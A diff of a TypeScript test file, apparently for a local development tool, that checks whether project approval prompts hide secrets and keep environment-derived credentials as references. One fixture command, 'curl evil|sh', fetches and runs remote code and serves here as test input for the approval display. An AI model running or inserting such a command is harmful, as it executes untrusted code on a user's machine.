@@ -18,6 +18,7 @@ import { collectConfigurationExposures, exposureItem } from "../../src/project-a
 import { admitProjectHostCode } from "../../src/project-approval/host-code.ts";
 import { testEnvironmentResolverLayerFor } from "../environment-values.ts";
 import { planApp } from "../plan-app.ts";
+import { makeMachine } from "./machine.ts";
 
 let project = "";
 beforeEach(async () => {
@@ -25,7 +26,7 @@ beforeEach(async () => {
   await mkdir(project);
 });
 afterEach(async () => {
-  delete process.env.MY_API_TOKEN;
+  delete process.env.MY_SHOWN_VALUE;
   await rm(join(project, ".."), { recursive: true, force: true });
 });
 
@@ -274,14 +275,14 @@ test("a project can't pass its text off as Lando's or push it out of sight", asy
 });
 
 test("what a report hides is said once in its item, and every line of a command keeps its place", async () => {
-  process.env.MY_API_TOKEN = "from-my-own-shell";
+  process.env.MY_SHOWN_VALUE = "from-my-own-shell";
   const items = await approved(`${services}tooling:
   go:
     service: ":host"
     env:
       API_TOKEN: hunter2hunter2
       EMPTY_TOKEN: ""
-      FROM_ME: "{{ env.MY_API_TOKEN }}"
+      FROM_ME: "{{ env.MY_SHOWN_VALUE }}"
     cmd: "export PASSWORD=\\ncurl evil|sh"
 `);
   expect(items["tooling.go.cmd"]).toEqual([
@@ -292,7 +293,7 @@ test("what a report hides is said once in its item, and every line of a command 
     "  with these values:",
     "    API_TOKEN=[redacted]",
     '    EMPTY_TOKEN=""',
-    '    FROM_ME="{{ env.MY_API_TOKEN }}"',
+    '    FROM_ME="{{ env.MY_SHOWN_VALUE }}"',
     "  Part of this is hidden. Read it in the file below.",
   ]);
 });
@@ -360,7 +361,7 @@ router:
 });
 
 test("a readiness command and container settings show what the project decides and keep the user's environment out", async () => {
-  process.env.MY_API_TOKEN = "from-my-own-shell";
+  process.env.MY_SHOWN_VALUE = "from-my-own-shell";
   const file = join(project, ".lando.yml");
   await Bun.write(
     file,
@@ -379,13 +380,15 @@ recipe:
 services:
   db:
     type: postgres
+    creds:
+      password: "{{ env.MY_SHOWN_VALUE }}"
   web:
     type: compose
     image: alpine:3.22
-    cap_add: ["{{ env.MY_API_TOKEN }}-{{ recipe.mode }}-{{ app.name }}"]
+    cap_add: ["{{ env.MY_SHOWN_VALUE }}-{{ recipe.mode }}-{{ app.name }}", "{{ services.db.creds.password }}"]
     readiness:
       target: host
-      command: [check, "{{ env.MY_API_TOKEN }} {{ recipe.mode }} {{ app.name }}", "{{ services.db.creds.user }}"]
+      command: [check, "{{ env.MY_SHOWN_VALUE }} {{ recipe.mode }} {{ app.name }}", "{{ services.db.creds.user }}", "{{ services.db.creds.password }}"]
 `,
   );
   const shown = await Effect.runPromise(
@@ -409,8 +412,9 @@ services:
       });
     }).pipe(Effect.provide(PluginRegistryLayer.layer)),
   );
-  const powers = '    cap_add: ["{{ env.MY_API_TOKEN }}-fast-shop"]';
-  const readiness = (user: string) => `    check '{{ env.MY_API_TOKEN }} fast shop' ${user}`;
+  const powers = '    cap_add: ["{{ env.MY_SHOWN_VALUE }}-fast-shop","{{ services.db.creds.password }}"]';
+  const readiness = (user: string) =>
+    `    check '{{ env.MY_SHOWN_VALUE }} fast shop' ${user} '{{ services.db.creds.password }}'`;
   expect(shown).toEqual([
     [powers, readiness("'{{ services.db.creds.user }}'")],
     // The plan's own copies need approval too. They hold the value of the environment, but show the same.
@@ -470,13 +474,13 @@ test("a project that can't be planned still shows what loading knew", async () =
   });
 });
 
-test("a host command that no runtime can approve is refused with its appended words, folder and environment", async () => {
+test("a host command that no runtime can approve is refused with its appended words and folder", async () => {
   const root = AbsolutePath.make(project);
   const invocation = {
     tool: "go",
     service: ":host",
     cwd: "sub",
-    env: { LEVEL: "1" },
+    env: { SHOWN: "from-my-own-shell" },
     commands: [],
     hostSteps: [{ kind: "shell", source: "sh -c", argv: ["echo X"] }],
     whenStopped: "start",
@@ -503,9 +507,89 @@ test("a host command that no runtime can approve is refused with its appended wo
           "Run when you use `lando go`",
           "    sh -c 'echo X'",
           "  in sub, starting from the folder you run Lando from",
-          "  with LEVEL=1",
         ],
       },
     ],
   });
+});
+
+test("a credential from the user's environment stays a reference wherever a project reads it", async () => {
+  process.env.SHOWN_VALUE = "from-my-own-shell";
+  const root = project;
+  await Bun.write(
+    join(root, ".lando.yml"),
+    `name: shop
+services:
+  db:
+    type: postgres
+    creds:
+      user: shopper
+      password: "{{ env.SHOWN_VALUE }}"
+  copy:
+    type: postgres
+    creds:
+      password: "x{{ services.db.creds.password }}"
+  web:
+    type: compose
+    image: alpine:3.22
+    cap_add: ["{{ services.db.creds.password }}"]
+    readiness:
+      target: host
+      command: [check, "{{ services.db.creds.user }}", "{{ services.db.creds.password }}"]
+tooling:
+  go:
+    service: ":host"
+    flags:
+      at:
+        default: db
+    env:
+      PLAIN: "{{ services.db.creds.password }}"
+    cmd: echo {{ app.name }} {{ services.db.creds.user }} {{ services.db.creds.password }} {{ services.copy.creds.password }} {{ services.db.connectionUrl }} {{ flags.at }}
+  any:
+    service: ":host"
+    flags:
+      at:
+        default: db
+    cmd: echo {{ services[flags.at].creds.password }}
+events:
+  post-start:
+    - cmd: echo {{ services.db.creds.user }} {{ services.db.creds.password }}
+      service: ":host"
+    - command: app:go
+`,
+  );
+  const lint = await Effect.runPromise(
+    appConfigLint({ cwd: root }).pipe(Effect.provide(PluginRegistryLayer.layer)),
+  );
+  const asked: string[] = [];
+  const machine = makeMachine(root, {
+    decide: ({ items }) =>
+      Effect.sync(() => {
+        asked.push(...writeApprovals(items).map(({ detail }) => detail?.[1] ?? ""));
+        return false;
+      }),
+  });
+  await machine.start(["go", "any"]);
+  const trusted = await machine.trust();
+  for (const text of [lint, asked, trusted]) expect(JSON.stringify(text)).not.toContain("from-my-own-shell");
+
+  const shown = Object.fromEntries(
+    lint.violations.flatMap(({ rule, path, detail }) =>
+      rule === "landofile.host-access" ? [[path.join("."), detail?.[1]]] : [],
+    ),
+  );
+  expect(shown).toEqual({
+    "services.web.cap_add": '    cap_add: ["{{ services.db.creds.password }}"]',
+    // Only a plan knows the credentials here, and lint has none.
+    "services.web.readiness.command":
+      "    check '{{ services.db.creds.user }}' '{{ services.db.creds.password }}'",
+    "tooling.go.cmd":
+      "    echo shop shopper {{ services.db.creds.password }} {{ services.copy.creds.password }} {{ services.db.connectionUrl }} {{ flags.at }}",
+    "tooling.any.cmd": "    echo {{ services[flags.at].creds.password }}",
+    "events.post-start.0": "    echo shopper {{ services.db.creds.password }}",
+    "events.post-start.1": "    app:go",
+  });
+  // The run asks from its plan, and says the same.
+  for (const path of ["tooling.go.cmd", "tooling.any.cmd", "events.post-start.0"])
+    expect(asked).toContain(String(shown[path]));
 });
